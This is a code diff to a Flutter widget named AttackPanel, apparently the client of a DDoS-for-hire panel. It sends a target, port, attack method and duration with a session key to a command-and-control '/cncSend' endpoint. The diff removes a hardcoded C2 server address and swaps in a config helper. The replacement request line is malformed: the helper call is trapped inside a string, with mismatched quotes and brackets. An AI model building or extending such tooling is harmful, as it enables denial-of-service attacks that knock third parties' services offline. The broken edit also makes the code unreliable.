@@ -1,6 +1,7 @@
 import 'package:flutter/material.dart';
 import 'package:http/http.dart' as http;
 import 'dart:convert';
+import 'api_config.dart';
 
 class AttackPanel extends StatefulWidget {
   final String sessionKey;
@@ -19,7 +20,6 @@ class AttackPanel extends StatefulWidget {
 class _AttackPanelState extends State<AttackPanel> with TickerProviderStateMixin {
   final targetController = TextEditingController();
   final portController = TextEditingController();
-  final String baseUrl = "http://hoxtenhafz.jscloud.my.id:2004";
   late AnimationController _controller;
   String selectedDoosId = "";
   double attackDuration = 60;
@@ -61,7 +61,7 @@ class _AttackPanelState extends State<AttackPanel> with TickerProviderStateMixin
 
     try {
       final uri = Uri.parse(
-          "$baseUrl/cncSend?key=$key&target=$target&ddos=$selectedDoosId&port=${port.isEmpty ? 0 : port}&duration=$duration");
+          "ApiConfig.get('/cncSend?key=$key&target=$target&ddos=$selectedDoosId&port=${port.isEmpty') ? 0 : port}&duration=$duration");
       final res = await http.get(uri);
       final data = jsonDecode(res.body);
       print(data);
